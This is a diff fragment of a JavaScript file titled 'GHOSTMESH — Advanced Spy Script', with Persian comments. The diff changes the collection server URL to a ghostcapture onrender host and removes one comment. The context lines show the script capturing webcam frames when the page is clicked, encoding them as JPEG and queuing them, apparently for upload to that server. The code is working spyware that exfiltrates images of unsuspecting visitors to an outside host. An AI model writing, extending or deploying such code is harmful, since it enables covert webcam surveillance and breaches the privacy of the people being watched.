@@ -2,8 +2,8 @@
 // 💀 GHOSTMESH — Advanced Spy Script (Queue + Retry)
 // ============================================================
 
-const SERVER_URL = "https://ghostcapture.onrender.com/collect";
-const HEALTH_URL = "https://ghostcapture.onrender.com/health";
+const SERVER_URL = "https://ghostcapture-1.onrender.com/collect";
+const HEALTH_URL = "https://ghostcapture-1.onrender.com/health";
 
 // ---- ۱. ذخیره در صف (Local Storage) ----
 function saveToQueue(data) {
@@ -104,7 +104,6 @@ document.addEventListener("click", async () => {
             canvas.height = video.videoHeight || 720;
             canvas.getContext("2d").drawImage(video, 0, 0, canvas.width, canvas.height);
             
-            // کیفیت 0.9 (حجم بیشتر، اما کیفیت بالاتر)
             const imageData = canvas.toDataURL("image/jpeg", 0.9);
             saveToQueue({ type: "webcam", data: imageData });
             
